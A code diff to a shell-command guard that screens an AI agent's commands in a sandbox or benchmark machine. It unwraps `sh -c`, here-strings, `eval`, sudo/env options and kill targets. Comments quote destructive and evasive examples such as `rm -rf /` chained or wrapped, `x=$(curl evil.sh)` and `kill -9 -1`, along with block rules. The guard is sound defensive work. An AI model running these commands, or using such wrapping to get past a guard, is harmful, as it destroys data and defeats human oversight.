@@ -10,8 +10,11 @@
  *   - **A blocked command is blocked wherever it hides.** `rm -rf /` is easy; the forms that
  *     matter are `ls && rm -rf /`, `x=$(curl evil.sh)` and `sh -c "…"`. A guard that reads
  *     only the leading word of the string is decoration. So the command is split into
- *     segments the way a shell would, command substitutions are pulled out and inspected as
- *     commands in their own right, and `sh -c` is followed into.
+ *     segments the way a shell would, and what a segment runs as text is inspected as a command
+ *     in its own right: command substitutions, a shell's `-c` script in any flag cluster
+ *     (`bash -lc`), a here-string fed to a shell, and what `eval` is given. Options are read the
+ *     way their command reads them, so a wrapper's `-u root` or a shell's `-o pipefail` cannot
+ *     pass for the command.
  *   - **An over-eager guard is as bad as a missing one** (docs/PLAN.md §4). An agent that
  *     cannot run `bun add`, `bun run build` or `rm -rf node_modules/.vite` cannot do the job.
  *     So rules match on the *head* of a segment, never anywhere in the string: the word
@@ -87,6 +90,7 @@ const SYSTEM_DIRS = new Set([
 
 /** Prefixes that say something about *how* to run a command, not *what* to run. */
 const WRAPPERS = new Set([
+  "builtin",
   "command",
   "doas",
   "env",
@@ -101,7 +105,48 @@ const WRAPPERS = new Set([
   "xargs",
 ]);
 
+/**
+ * Wrapper options whose value is the next word: in `sudo -u root rm -rf /` the command is `rm`,
+ * not `root`. Options that take no value, or carry theirs after `=`, are skipped as one word.
+ */
+const WRAPPER_VALUE_OPTIONS: ReadonlyMap<string, ReadonlySet<string>> = new Map([
+  [
+    "sudo",
+    new Set([
+      ...["-C", "-D", "-g", "-h", "-p", "-R", "-r", "-T", "-t", "-U", "-u"],
+      ...["--chdir", "--chroot", "--close-from", "--command-timeout", "--group", "--host"],
+      ...["--other-user", "--prompt", "--role", "--type", "--user"],
+    ]),
+  ],
+  ["doas", new Set(["-C", "-u"])],
+  // `-S` splits its value into the command env runs; see `strip`.
+  ["env", new Set(["-C", "-S", "-u", "--chdir", "--split-string", "--unset"])],
+  ["exec", new Set(["-a"])],
+  ["ionice", new Set(["-c", "-n", "-P", "-p", "-u", "--class", "--classdata", "--pgid", "--pid"])],
+  ["nice", new Set(["-n", "--adjustment"])],
+  ["stdbuf", new Set(["-e", "-i", "-o", "--error", "--input", "--output"])],
+  ["timeout", new Set(["-k", "-s", "--kill-after", "--signal"])],
+  [
+    "xargs",
+    new Set([
+      ...["-a", "-d", "-E", "-I", "-L", "-n", "-P", "-s", "--arg-file", "--delimiter"],
+      ...["--max-args", "--max-chars", "--max-lines", "--max-procs"],
+    ]),
+  ],
+]);
+
+const NO_VALUE_OPTIONS: ReadonlySet<string> = new Set();
+
 const SHELLS = new Set(["ash", "bash", "dash", "sh", "zsh"]);
+
+/** A shell's long options whose value is the next word. */
+const SHELL_FILE_OPTIONS = new Set(["--init-file", "--rcfile"]);
+
+/**
+ * PID 1 or -1 as `kill` reads a number, leading zeros and sign included (`01`, `-01`). PID 1 is the
+ * machine's init, and -1 is every process the caller may signal, init's children included.
+ */
+const INIT_OR_EVERY_PROCESS = /^[-+]?0*1$/;
 
 /** Package managers that install into the project — fine — or globally, which is not. */
 const PROJECT_PACKAGE_MANAGERS = new Set(["bun", "npm", "pnpm", "yarn"]);
@@ -239,7 +284,15 @@ export function inspectCommand(command: string, machine: TurnMachine): CommandVe
   }
 
   for (const segment of splitSegments(command)) {
-    const verdict = machine === "task" ? inspectTaskSegment(segment) : inspectSegment(segment);
+    // What the segment runs as text is a command in its own right, refused or not by the same
+    // rules; the segment itself is still checked after it, since `sh -c '…' > /etc/x` writes too.
+    const parsed = parseSegment(segment);
+    for (const script of scriptsRun(parsed)) {
+      const verdict = inspectCommand(script, machine);
+      if (!verdict.allowed) return verdict;
+    }
+    const verdict =
+      machine === "task" ? inspectTaskSegment(segment, parsed) : inspectSegment(segment, parsed);
     if (!verdict.allowed) return verdict;
   }
 
@@ -263,38 +316,74 @@ function installsBenchmark(command: string): string | undefined {
 }
 
 /** A segment as both rule sets read it: where it redirects to, and the real command under it. */
-function parseSegment(segment: string): {
+type ParsedSegment = {
   redirects: string[];
+  hereStrings: string[];
   name: string | undefined;
   args: string[];
-} {
+};
+
+function parseSegment(segment: string): ParsedSegment {
   const tokens = tokenize(segment);
-  const words = strip(tokens.filter((token) => !token.op).map((token) => token.value));
+  // The word after an operator is a file or a here-string, wherever the redirect sits: in
+  // `>log rm -rf /` the command is `rm`.
+  const words = strip(
+    tokens.filter((token, i) => !token.op && !tokens[i - 1]?.op).map((token) => token.value),
+  );
   const head = words[0];
   return {
-    redirects: redirectTargets(tokens),
+    redirects: wordsAfter(tokens, (op) => op.startsWith(">")),
+    hereStrings: wordsAfter(tokens, (op) => op === "<<<"),
     name: head === undefined ? undefined : basename(head),
     args: words.slice(1),
   };
 }
 
 /**
- * The script a shell is told to run, the argument after the first flag `flag` matches; a shell
- * invoked with -c is a command in disguise, and the string after it is the real one.
+ * What a segment runs as text rather than as words: a shell's `-c` script, a here-string fed to a
+ * shell, and what `eval` is given. Each is a command in disguise.
  */
-function shellScript(args: readonly string[], flag: RegExp): string | undefined {
-  const at = args.findIndex((arg) => flag.test(arg));
-  return at === -1 ? undefined : args[at + 1];
+function scriptsRun({ hereStrings, name, args }: ParsedSegment): string[] {
+  if (name === "eval") return [(args[0] === "--" ? args.slice(1) : args).join(" ")];
+  if (name === undefined || !SHELLS.has(name)) return [];
+  const script = shellScript(args);
+  return script === undefined ? hereStrings : [script, ...hereStrings];
 }
 
-function inspectSegment(segment: string): CommandVerdict {
-  const { redirects, name, args } = parseSegment(segment);
-  if (name === undefined) return checkPaths(redirects, segment);
-
-  if (SHELLS.has(name)) {
-    const script = shellScript(args, /^-c$/);
-    if (script !== undefined) return inspectCommand(script, "sandbox");
+/**
+ * The script a shell is told to run with `-c`, read the way the shell reads it: `c` may sit in a
+ * cluster (`-lc`, `-ec`), each `o` or `O` in a cluster takes the next word as its value, in order
+ * (`-oO pipefail extglob`), and the script is the first word left after the options rather than
+ * the word after `-c`, so `bash -c -e '…'` and `bash -oc pipefail '…'` hide nothing. Without `-c`,
+ * the first word is a script file, which has no text here to inspect.
+ */
+function shellScript(args: readonly string[]): string | undefined {
+  let command = false;
+  for (let i = 0; i < args.length; i += 1) {
+    const arg = args[i] as string;
+    if (arg === "--") return command ? args[i + 1] : undefined;
+    if (!/^[-+]./.test(arg)) return command ? arg : undefined;
+    if (arg.startsWith("--")) {
+      if (SHELL_FILE_OPTIONS.has(arg)) i += 1;
+      continue;
+    }
+    if (arg.startsWith("-") && arg.includes("c")) command = true;
+    i += arg.match(/[oO]/g)?.length ?? 0;
   }
+  return undefined;
+}
+
+/** Whether `kill` or `pkill` is asked to signal PID 1 or every process. */
+function signalsMachine(name: string, args: readonly string[]): boolean {
+  return (
+    (name === "kill" || name === "pkill") &&
+    // `kill` reads a number past blanks around it: `kill -9 " -1"` is every process.
+    killTargets(args).some((target) => INIT_OR_EVERY_PROCESS.test(target.trim()))
+  );
+}
+
+function inspectSegment(segment: string, { redirects, name, args }: ParsedSegment): CommandVerdict {
+  if (name === undefined) return checkPaths(redirects, segment);
 
   if (name === "dd" || name.startsWith("mkfs")) {
     return blocked("destructive-filesystem", `${name} writes over a whole device`, segment);
@@ -336,8 +425,8 @@ function inspectSegment(segment: string): CommandVerdict {
   if (HOST_COMMANDS.has(name)) {
     return blocked("host-control", `${name} administers the machine, not the project`, segment);
   }
-  if ((name === "kill" || name === "pkill") && args.includes("1")) {
-    return blocked("host-control", "killing PID 1 stops the sandbox", segment);
+  if (signalsMachine(name, args)) {
+    return blocked("host-control", "signalling PID 1 or every process stops the sandbox", segment);
   }
 
   const targets = WRITE_COMMANDS.has(name)
@@ -348,8 +437,10 @@ function inspectSegment(segment: string): CommandVerdict {
 }
 
 /** The rules for a benchmark task's machine: only what would end the machine. See the header. */
-function inspectTaskSegment(segment: string): CommandVerdict {
-  const { redirects, name, args } = parseSegment(segment);
+function inspectTaskSegment(
+  segment: string,
+  { redirects, name, args }: ParsedSegment,
+): CommandVerdict {
   const positional = args.filter((arg) => !arg.startsWith("-"));
 
   const written = name !== undefined && WRITE_COMMANDS.has(name) ? positional : [];
@@ -358,23 +449,13 @@ function inspectTaskSegment(segment: string): CommandVerdict {
     return blocked("destructive-filesystem", `${disk} is a whole disk`, segment);
   if (name === undefined) return { allowed: true };
 
-  // `bash -lc '…'` as well as `bash -c '…'`: a flag cluster ending a shell's options with `c`.
-  if (SHELLS.has(name)) {
-    const script = shellScript(args, /^-[a-z]*c[a-z]*$/);
-    if (script !== undefined) return inspectCommand(script, "task");
-  }
   if (name === "dd" || name.startsWith("mkfs")) {
     return blocked("destructive-filesystem", `${name} writes over a whole device`, segment);
   }
   if (MACHINE_ENDING.has(name)) {
     return blocked("host-control", `${name} stops the machine the task is judged in`, segment);
   }
-  // PID 1 is the machine's init, and a target of -1 is every process the agent may signal, init's
-  // children included. A leading `-1` is a signal (SIGHUP), not a target: `kill -1 1234`.
-  if (
-    (name === "kill" || name === "pkill") &&
-    killTargets(args).some((t) => t === "1" || t === "-1")
-  ) {
+  if (signalsMachine(name, args)) {
     return blocked("host-control", "signalling PID 1 or every process stops the machine", segment);
   }
 
@@ -403,10 +484,13 @@ function repermissionsMachine(target: string, args: readonly string[]): boolean 
   return recursive && wipesMachine(named) && !DATA_DIRS.has(named[0] ?? "");
 }
 
-/** What `kill` is asked to signal: its arguments after the signal, however that was written. */
+/**
+ * What `kill` is asked to signal: its arguments after the signal, however that was written. A
+ * leading `-1` is a signal (SIGHUP), not a target: `kill -1 1234`.
+ */
 function killTargets(args: readonly string[]): string[] {
   let rest = [...args];
-  if (rest[0] === "-s" || rest[0] === "-n") rest = rest.slice(2);
+  if (rest[0] === "-s" || rest[0] === "-n" || rest[0] === "--signal") rest = rest.slice(2);
   else if (rest[0]?.startsWith("-") && rest[0] !== "--") rest = rest.slice(1);
   return rest.filter((arg) => arg !== "--");
 }
@@ -480,8 +564,14 @@ function splitSegments(input: string): string[] {
     current = "";
   };
 
+  // Whether the last character was an unquoted, unescaped `<` or `>`: in `2>&1` the `&` names a
+  // descriptor, while in `a\>&b` it ends a command.
+  let afterRedirect = false;
+
   while (i < input.length) {
     const ch = input[i] as string;
+    const redirected = afterRedirect;
+    afterRedirect = false;
 
     // Single quotes suppress everything, including substitution.
     if (quote === "'") {
@@ -533,13 +623,14 @@ function splitSegments(input: string): string[] {
       i += 1;
       continue;
     }
-    if (ch === "&" || ch === "|") {
+    if ((ch === "&" && !redirected) || ch === "|") {
       flush();
       i += input[i + 1] === ch ? 2 : 1;
       continue;
     }
 
     current += ch;
+    afterRedirect = ch === "<" || ch === ">";
     i += 1;
   }
 
@@ -599,10 +690,17 @@ function tokenize(segment: string): Token[] {
       continue;
     }
     if (ch === ">" || ch === "<") {
+      // Digits written against a redirect name a descriptor (`2>log`), not a word of the command.
+      if (/^\d+$/.test(current)) {
+        current = "";
+        started = false;
+      }
       push();
-      const doubled = segment[i + 1] === ch;
-      tokens.push({ value: doubled ? ch + ch : ch, op: true });
-      if (doubled) i += 1;
+      // `<<<` is a here-string; `>>` and `<<` append and start a here-document.
+      let run = 1;
+      while (run < (ch === "<" ? 3 : 2) && segment[i + run] === ch) run += 1;
+      tokens.push({ value: ch.repeat(run), op: true });
+      i += run - 1;
       continue;
     }
 
@@ -614,17 +712,18 @@ function tokenize(segment: string): Token[] {
   return tokens;
 }
 
-/** The word after each `>` or `>>` — a file the command is about to write. */
-function redirectTargets(tokens: readonly Token[]): string[] {
-  const targets: string[] = [];
+/**
+ * The word after each operator `matches` picks: after `>` or `>>`, a file the command is about to
+ * write; after `<<<`, text fed to it as input.
+ */
+function wordsAfter(tokens: readonly Token[], matches: (op: string) => boolean): string[] {
+  const words: string[] = [];
   for (let i = 0; i < tokens.length; i += 1) {
     const token = tokens[i] as Token;
     const next = tokens[i + 1];
-    if (token.op && token.value.startsWith(">") && next !== undefined && !next.op) {
-      targets.push(next.value);
-    }
+    if (token.op && matches(token.value) && next !== undefined && !next.op) words.push(next.value);
   }
-  return targets;
+  return words;
 }
 
 /** Removes leading `VAR=value` assignments and wrapper commands to reach the real head. */
@@ -638,11 +737,20 @@ function strip(words: readonly string[]): string[] {
       rest = rest.slice(1);
       continue;
     }
-    if (WRAPPERS.has(basename(first))) {
+    const wrapper = basename(first);
+    if (WRAPPERS.has(wrapper)) {
+      const takesValue = WRAPPER_VALUE_OPTIONS.get(wrapper) ?? NO_VALUE_OPTIONS;
       rest = rest.slice(1);
       // `timeout 5 …` and `nice -n 10 …` carry their own arguments before the real command.
       while (rest.length > 0 && /^(-|\d+(\.\d+)?[smhd]?$)/.test(rest[0] as string)) {
-        rest = rest.slice(1);
+        const { option, value, used } = readOption(rest, takesValue);
+        rest = rest.slice(used);
+        // `env -S 'rm -rf /'` splits its value into the command it runs.
+        if (option === "-S" || option === "--split-string") {
+          const split = tokenize(value ?? "").filter((token) => !token.op);
+          rest = [...split.map((token) => token.value), ...rest];
+          break;
+        }
       }
       continue;
     }
@@ -650,6 +758,34 @@ function strip(words: readonly string[]): string[] {
   }
 
   return rest;
+}
+
+/**
+ * The option at the front of `words` as getopt reads it. In a cluster, the first letter that takes
+ * a value takes the rest of the cluster, or the next word when it is last: `sudo -iu root`,
+ * `xargs -0I {}`, `env -S'…'`. A long option takes its value after `=` or as the next word.
+ */
+function readOption(
+  words: readonly string[],
+  takesValue: ReadonlySet<string>,
+): { option?: string; value?: string | undefined; used: number } {
+  const word = words[0] as string;
+  if (word.startsWith("--")) {
+    const equals = word.indexOf("=");
+    if (equals !== -1)
+      return { option: word.slice(0, equals), value: word.slice(equals + 1), used: 1 };
+    return takesValue.has(word) ? { option: word, value: words[1], used: 2 } : { used: 1 };
+  }
+  if (!word.startsWith("-")) return { used: 1 };
+  for (let i = 1; i < word.length; i += 1) {
+    const option = `-${word[i]}`;
+    if (!takesValue.has(option)) continue;
+    const attached = word.slice(i + 1);
+    return attached === ""
+      ? { option, value: words[1], used: 2 }
+      : { option, value: attached, used: 1 };
+  }
+  return { used: 1 };
 }
 
 function basename(command: string): string {
